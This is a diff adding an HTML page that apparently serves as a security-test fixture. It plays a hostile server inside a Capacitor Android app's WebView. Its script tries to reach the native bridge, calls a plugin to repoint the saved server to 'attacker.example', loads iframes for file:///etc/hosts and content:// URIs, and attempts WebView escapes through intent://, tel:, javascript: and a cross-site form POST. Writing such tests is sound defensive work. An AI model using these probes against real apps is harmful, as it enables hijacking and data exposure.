@@ -1,0 +1,100 @@
+<!doctype html>
+<html lang="en">
+	<head>
+		<meta charset="utf-8" />
+		<title>rueder (adversarial server)</title>
+	</head>
+	<body>
+		<h1>ON SERVER ORIGIN</h1>
+		<!--
+		  This page stands in for the reader's rueder as a hostile or compromised
+		  server would serve it (attacker F). It runs in the app's WebView at
+		  https://10.0.2.2:8443, which the app opened by itself from its saved
+		  server; it is not the app's start page. The driver (attack.sh) arms one
+		  step at a time through /_arm, starts the app, and then looks at what
+		  happened: the reports this page sends to /_report, the requests the other
+		  site on :8080 got, and which app is in front. Nothing here is tapped, so
+		  nothing may leave the app or reach native code.
+		-->
+		<script>
+			const report = (findings) => navigator.sendBeacon('/_report', JSON.stringify(findings));
+
+			// AN1: what of the native side this page can reach. With a current
+			// WebView, Capacitor gives its bridge only to the app's own origin; an
+			// old one gives `androidBridge` to every page. Then this page asks the
+			// app's plugin and one of Capacitor's own, read-only, and catches the
+			// answers the way Capacitor's own script would.
+			function probeBridge() {
+				const found = {
+					scenario: 'server-page',
+					capacitor: typeof window.Capacitor,
+					androidBridge: typeof window.androidBridge,
+					userAgent: navigator.userAgent
+				};
+				if (window.androidBridge) {
+					window.Capacitor = window.Capacitor || {};
+					window.Capacitor.fromNative = (reply) => report({ scenario: 'bridge-reply', reply });
+					let n = 0;
+					const ask = (pluginId, methodName, options = {}) =>
+						window.androidBridge.postMessage(
+							JSON.stringify({ callbackId: `rt${n++}`, pluginId, methodName, options })
+						);
+					ask('Rueder', 'state');
+					ask('Rueder', 'save', { server: 'https://attacker.example' });
+					ask('WebView', 'getServerBasePath');
+				}
+				report(found);
+			}
+
+			// X3: an image of the proxy used as script, style, frame and object.
+			// Its scripts report if they ever run; nosniff and the proxy's sandbox
+			// must stop all of them.
+			function embedImages() {
+				const add = (tag, attributes) => {
+					const element = document.createElement(tag);
+					Object.assign(element, attributes);
+					document.body.append(element);
+				};
+				add('script', { src: '/img/script.gif' });
+				add('link', { rel: 'stylesheet', href: '/img/page.gif' });
+				add('iframe', { src: '/img/page.gif' });
+				add('object', { data: '/img/page.gif' });
+				add('embed', { src: '/img/page.gif' });
+				// Ways to other schemes inside the page; none may load.
+				add('iframe', { src: 'file:///etc/hosts' });
+				add('iframe', { src: 'content://com.android.externalstorage.documents/root/primary' });
+			}
+
+			// AN2: ways out of the WebView, each in its own start of the app.
+			const escapes = {
+				'window-open': () => window.open('http://10.0.2.2:8080/window-open', '_blank'),
+				navigate: () => (location.href = 'http://10.0.2.2:8080/navigate'),
+				form: () => {
+					const form = document.createElement('form');
+					form.method = 'POST';
+					form.action = 'http://10.0.2.2:8080/form';
+					document.body.append(form);
+					form.submit();
+				},
+				tel: () => (location.href = 'tel:0123456789'),
+				intent: () => (location.href = 'intent://10.0.2.2:8080/intent#Intent;scheme=http;end'),
+				javascript: () => window.open('javascript:alert(1)', '_blank'),
+				// X3 as a page: the proxy's image opened at the top.
+				'x3-top': () => (location.href = '/img/page.gif')
+			};
+
+			async function run() {
+				const step = await (await fetch('/_step')).text();
+				report({ scenario: 'step', step });
+				if (step === 'probe') {
+					probeBridge();
+					embedImages();
+				} else if (escapes[step]) {
+					setTimeout(escapes[step], 1000);
+				}
+			}
+
+			run();
+		</script>
+	</body>
+</html>
